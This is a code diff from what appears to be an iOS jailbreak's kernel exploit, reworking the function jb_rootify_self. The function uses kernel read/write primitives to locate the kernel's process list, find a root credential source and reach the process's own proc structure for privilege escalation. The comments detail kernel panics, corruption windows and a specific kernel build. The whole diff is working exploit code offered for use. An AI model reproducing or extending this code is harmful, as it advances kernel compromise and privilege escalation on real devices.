@@ -902,16 +902,6 @@ int jb_rootify_self(jb_log_block_t logger)
 
     int status = KRWStatusOK;
     BOOL bulkSessionOpen = NO;
-    /* The acknowledged bulk cache freezes the flavor-3 statistics record,
-     * and eleven boots show the kernel's maintenance task responding by
-     * parking an invalid snapshot pointer (0xffffffff660000f0) into
-     * [control+0x18] that the next statistics caller -- ours or any other
-     * process's -- dereferences and panics.  No freeze value combination
-     * prevents it (absurd, plausible-tick, never-stale, stale all fired).
-     * The sealed read path survived 60 s of continuous use in earlier runs,
-     * so the read-only phase runs on sealed reads by default; the bulk
-     * session stays available behind TERMINUS_BULK_SESSION=1 for
-     * diagnosis. */
     /* The bulk session's 14 boots of garbage-parking panics were traced to
      * the zero-cluster DMA junk canonicalizing into fake kernel pointers -
      * fixed by the strict VA check and the zero-cluster slot removal, not
@@ -919,41 +909,25 @@ int jb_rootify_self(jb_log_block_t logger)
      * stall per read under strain, so the read-only phase runs on the bulk
      * session again (milliseconds per read).  The repair and idle-restore
      * guards from the sealed era remain active. */
-    if (krw_kread_bulk_session_begin() == KRWStatusOK) {
-        bulkSessionOpen = YES;
-    } else {
-        JBLog(logger, @"JB BULK session unavailable, falling back to sealed reads");
-    }
-
-    /* Primary: the static allproc candidate table, validated by LIST_HEAD
-     * semantics.  The SMR pid-hash path needs the kernel's actual hash
-     * constants, which the 24B119/T8122 build does not share with the
-     * Dopamine fork this format came from (its fmix32 constants are absent
-     * from this kernel binary), and each failed slot burns a full retarget
-     * cycle of ANE operations.  Every extra operation widens the window for
-     * the stray-store corruption behind the mutex-interlock panic, so the
-     * dead pid-hash probes are disabled (kept behind --run-pidhash for
-     * diagnosis). */
-    uint64_t pidHashRoot = 0;
-    BOOL tryPidHash = getenv("TERMINUS_RUN_PIDHASH") != NULL;
-    if (tryPidHash) {
-        status = JBFindSelfViaPidHash(info.kernelSlide, &selfProc,
-                                      &pidHashRoot, logger);
-    } else {
-        status = JBFail(@"pid-hash probes disabled (use --run-pidhash)");
+    /* Phase the exposure: the allproc table resolution reads LIST HEADS -
+     * if the kernel's statistics aggregation ever fires its live path while
+     * a list head is the retarget window, the write corrupts allproc
+     * system-wide (the 223915 PAC panic in xpcproxy's spawn path).  Resolve
+     * the table and the root-cred source on sealed reads, then open the
+     * bulk session only for the self-proc walk, whose windows are heap proc
+     * structs - writable, low-value targets. */
+    JBLog(logger, @"JB PIDHASH disabled; resolving allproc on sealed reads");
+    status = JBResolveAllProc(info.kernelSlide, &allproc, logger);
+    if (status == KRWStatusOK) {
+        status = JBFindRootCredSource(allproc, &kernProc, logger);
     }
     if (status == KRWStatusOK) {
-        kernProc = pidHashRoot;
-    } else {
-        JBLog(logger, @"JB PIDHASH unavailable, falling back to allproc");
-        status = JBResolveAllProc(info.kernelSlide, &allproc, logger);
-        if (status == KRWStatusOK) {
-            status = JBFindRootCredSource(allproc, &kernProc, logger);
+        if (krw_kread_bulk_session_begin() == KRWStatusOK) {
+            bulkSessionOpen = YES;
+        } else {
+            JBLog(logger, @"JB BULK session unavailable, falling back to sealed reads");
         }
-        if (status == KRWStatusOK) {
-            status = JBFindSelfProc(allproc, &selfProc, bulkSessionOpen,
-                                    logger);
-        }
+        status = JBFindSelfProc(allproc, &selfProc, bulkSessionOpen, logger);
     }
     if (status == KRWStatusOK) {
         status = JBResolveObjects(selfProc, &procRO, &task, &map, &pmap,
